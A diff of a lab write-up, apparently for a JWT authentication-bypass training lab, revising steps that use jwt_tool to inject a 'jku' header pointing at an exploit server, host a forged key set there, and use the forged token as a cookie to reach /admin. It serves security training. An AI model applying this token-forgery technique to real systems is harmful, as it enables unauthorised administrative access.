@@ -180,19 +180,14 @@
     1. Log in as `wiener:peter`.
     2. Run [`jwt_tool`](https://github.com/ticarpi/jwt_tool):
         ```sh
-        python3 jwt_tool.py <JWT> -X s -T
+        python3 jwt_tool.py <JWT> -X s -ju exploit-uuid.exploit-server.net -T
         ```
-    3. Copy the generated output from the url onto the *exploit* server.
-    4. Run command:
+    3. Run and paste the result from clipboard to the exploit-server.
         ```sh
-
+        cat ~/.jwt_tool/jwttool_custom_jwks.json | pbcopy
         ```
-    5. During tampering change:
-            
-            1. `"kid": "uuid"` -> `"kid": "jwt_tool"`.
-            2. `"sub": "wiener"` -> `"sub": "administrator"`.
+    4. Copy the crafted JWT and set it as the cookie for the rest of the *requests*.
+    5. Go to `/admin`, and delete poor `carlos`.
 
-    6. Use cookie to access `/admin` panel.
-    7. Delete poor `carlos`.
 
 </details>
